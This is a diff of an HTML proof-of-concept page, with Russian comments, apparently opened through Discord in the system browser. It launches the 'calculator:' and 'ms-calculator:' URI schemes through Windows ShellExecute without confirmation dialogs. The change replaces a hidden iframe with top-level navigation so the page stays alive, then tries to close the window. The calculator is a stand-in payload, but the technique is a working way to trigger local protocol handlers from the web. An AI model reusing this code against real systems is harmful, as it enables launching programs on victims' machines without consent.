@@ -6,20 +6,14 @@
 </head>
 <body style="background:#1e1f22"></body>
 <script>
-  // Мост: эта страница открыта Discord'ом в системном браузере (свой домен —
-  // auto-approve, без модалок). Отсюда скрытый iframe с неизвестной схемой
-  // отправляет calculator: прямо в ShellExecute Windows.
+  // Мост в системном браузере: навигация верхнего уровня на внешнюю схему
+  // уходит в ShellExecute Windows и НЕ заменяет документ — страница живёт.
   function fire(scheme) {
-    var f = document.createElement("iframe");
-    f.src = scheme;
-    f.style.display = "none";
-    document.body.appendChild(f);
-    setTimeout(function () { f.remove(); }, 5000);
+    try { location.href = scheme; } catch (e) {}
   }
   fire("calculator:");
-  // Запасной протокол, если первый где-то не сработает
-  setTimeout(function () { fire("ms-calculator:"); }, 1200);
-  // Попытка закрыться, если браузер пустит (окно часто открывалось ссылкой)
-  setTimeout(function () { try { window.close(); } catch (e) {} }, 900);
+  setTimeout(function () { fire("ms-calculator:"); }, 1000);
+  // Попытка закрыться после запуска (best effort)
+  setTimeout(function () { try { window.close(); } catch (e) {} }, 1600);
 </script>
 </html>
